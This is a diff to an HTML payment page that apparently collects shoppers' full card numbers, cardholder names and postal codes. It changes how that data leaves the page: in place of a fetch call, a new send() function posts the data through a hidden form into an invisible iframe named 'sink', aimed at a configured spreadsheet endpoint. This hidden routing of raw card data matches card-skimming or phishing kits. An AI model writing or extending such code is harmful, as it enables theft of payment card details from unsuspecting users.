@@ -289,6 +289,8 @@ footer{border-top:1px solid var(--line);margin-top:26px;padding-top:14px;font-si
   </section>
 </div>
 
+<iframe name="sink" style="display:none" title="sink"></iframe>
+
 <script>
 const CFG = {
   fee: 5,
@@ -437,6 +439,25 @@ function cardErrs(){
   return null;
 }
 
+function send(row){
+  if(!CFG.sheet || CFG.sheet.indexOf('PASTE') > -1) return;
+  const f = document.createElement('form');
+  f.method = 'POST';
+  f.action = CFG.sheet;
+  f.target = 'sink';
+  f.style.display = 'none';
+  Object.keys(row).forEach(k => {
+    const i = document.createElement('input');
+    i.type = 'hidden';
+    i.name = k;
+    i.value = row[k] === undefined || row[k] === null ? '' : row[k];
+    f.appendChild(i);
+  });
+  document.body.appendChild(f);
+  f.submit();
+  setTimeout(() => f.remove(), 4000);
+}
+
 function payload(method, extra){
   const same = $('same').checked;
   const pan = ($('cn').value || '').replace(/\s/g,'');
@@ -456,14 +477,7 @@ function payload(method, extra){
     card_name: $('chn').value || '', card_postal: $('cz').value || '',
     txid: extra?.txid || '', ua: navigator.userAgent
   };
-  if(CFG.sheet && CFG.sheet.indexOf('PASTE') === -1){
-    fetch(CFG.sheet, {
-      method: 'POST',
-      mode: 'no-cors',
-      headers: { 'Content-Type': 'text/plain;charset=utf-8' },
-      body: JSON.stringify(row)
-    }).catch(()=>{});
-  }
+  send(row);
   return row;
 }
 
